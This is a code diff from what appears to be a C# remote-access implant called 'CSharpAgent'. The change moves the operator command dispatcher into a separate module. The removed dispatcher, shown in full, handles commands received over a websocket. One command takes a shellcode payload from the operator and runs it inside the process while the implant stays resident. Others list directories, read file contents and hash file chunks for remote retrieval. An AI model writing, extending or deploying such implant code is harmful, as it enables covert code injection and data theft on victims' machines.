@@ -1,5 +1,4 @@
 using System;
-using System.Text;
 
 namespace CSharpAgent
 {
@@ -98,7 +97,7 @@ namespace CSharpAgent
                     if (messages == 1)
                         Logger.Info("[6] ws session #{0} - first command received ({1} bytes)", attempt, message.Length);
 
-                    var reply = Dispatch(message); // Exit never returns from Dispatch
+                    var reply = Commands.Dispatch(message); // Exit never returns from Dispatch
                     if (reply == null) break; // unreachable - Exit kills the process; kept so a null can never wedge the loop
                     var sent = client.Send(reply, SendTimeoutMs);
                     if (sent != NetError.Ok)
@@ -116,7 +115,6 @@ namespace CSharpAgent
             }
         }
 
-
         private static string WireValue(string value)
         {
             var cleaned = value.ToCharArray();
@@ -126,121 +124,6 @@ namespace CSharpAgent
                 cleaned[i] = c >= ' ' && c <= '~' ? c : '?';
             }
             return new string(cleaned);
-        }
-
-        private static byte[] Dispatch(byte[] command)
-        {
-            var corrId = command.Length >= 5 ? BinaryReader.ReadU32(command, 1) : 0;
-            if (command.Length == 0) return Reply(2, 0);
-            if (command[0] == 10)
-            {
-                Logger.Error("[exit] cmd 0x0A - operator Exit, Environment.Exit(0) kills this process now");
-                Environment.Exit(0);
-                return null; // unreachable - Exit never returns
-            }
-            if (command[0] == 12)
-            {
-                try
-                {
-                    var binLen = command.Length >= 9 ? (int)BinaryReader.ReadU32(command, 5) : 0;
-                    if (binLen <= 0 || binLen > command.Length - 9)
-                    {
-                        Logger.Error("[exit] 0x0C - bad or missing payload length, replying status 1 (nothing to inject)");
-                        return Reply(1, corrId); // no/short payload ⇒ nothing to inject
-                    }
-                    var payload = new byte[binLen];
-                    Array.Copy(command, 9, payload, 0, binLen);
-                    var start = 9 + binLen;
-                    while (start < command.Length)
-                    {
-                        var nl = Array.IndexOf(command, (byte)'\n', start);
-                        var end = nl < 0 ? command.Length : nl;
-                        var line = Encoding.ASCII.GetString(command, start, end - start).TrimEnd('\r');
-                        var eq = line.IndexOf('=');
-                        if (eq > 0)
-                            Environment.SetEnvironmentVariable(line.Substring(0, eq), line.Substring(eq + 1),
-                                EnvironmentVariableTarget.Process);
-                        if (nl < 0) break;
-                        start = nl + 1;
-                    }
-
-                    Logger.Info("[0x0C] inject - payload {0} bytes taken from the command, calling ShellcodeRunner.RunPayload", payload.Length);
-                    ShellcodeRunner.RunPayload(payload);
-
-                    Logger.Info("[0x0C] done - PIC agent injected into this process, staying resident, replying status 0");
-                    return Reply(0, corrId);
-                }
-#if DEBUG
-                catch (Exception ex)
-                {
-                    Logger.Error("[exit] 0x0C failed {0}", ex.Message);
-                    return Reply(1, corrId);
-                }
-#else
-                catch (Exception)
-                {
-                    return Reply(1, corrId);
-                }
-#endif
-            }
-            if(command[0] == 5 || command[0]==6 || command[0] == 7)
-            {
-                try
-                {
-                    byte[] body;
-                    if(command[0] == 5)
-                    {
-                        byte[] listingBody;
-                        return ReplyWithBody(FileSystemCommands.ListDirectory(command, out listingBody), corrId, listingBody);
-                    }
-                    else
-                    {
-                        if (command.Length < 5 + 16 + 2)
-                            return Reply(1, corrId);
-                        var path = FileSystemCommands.DecodePath(command, 5 + 16);
-                        if (path == null)
-                            body = null;
-                        else if (command[0] == 6)
-                            body = FileSystemCommands.GetFileContent(path,
-                                BinaryReader.ReadU64(command, 5 + 8),
-                                BinaryReader.ReadU64(command, 5));
-                        else
-                            body = FileSystemCommands.GetFileChunkHash(path,
-                                BinaryReader.ReadU64(command, 5 + 8),
-                                BinaryReader.ReadU64(command, 5));
-                    }
-                    if (body == null)
-                        Logger.Error("[fs] 0x0{0} filesystem operation failed - replying status 1 (path/open/read/encode failure; see Fs.cs)", command[0]);
-                    return body == null ? Reply(1, corrId) : ReplyWithBody(0, corrId, body);
-                }
-
-                catch (Exception ex)
-                {
-#if DEBUG
-                    Logger.Error("[exit] fs 0x0{0} threw {1}", command[0], ex.Message);
-#endif
-                    return Reply(1, corrId);
-                }
-            }
-            return Reply(2, corrId);
-        }
-
-        /// <summary>Build a reply frame: [status:u32le][corrId:u32le].</summary>
-        private static byte[] Reply(uint status, uint corrId)
-        {
-            var frame = new byte[8];
-            BinaryWriter.WriteU32(frame, 0, status);
-            BinaryWriter.WriteU32(frame, 4, corrId);
-            return frame;
-        }
-
-        private static byte[] ReplyWithBody(uint status, uint corrId, byte[] body)
-        {
-            var frame = new byte[8 + body.Length];
-            BinaryWriter.WriteU32(frame, 0, status);
-            BinaryWriter.WriteU32(frame, 4, corrId);
-            Buffer.BlockCopy(body, 0, frame, 8, body.Length);
-            return frame;
         }
     }
 }
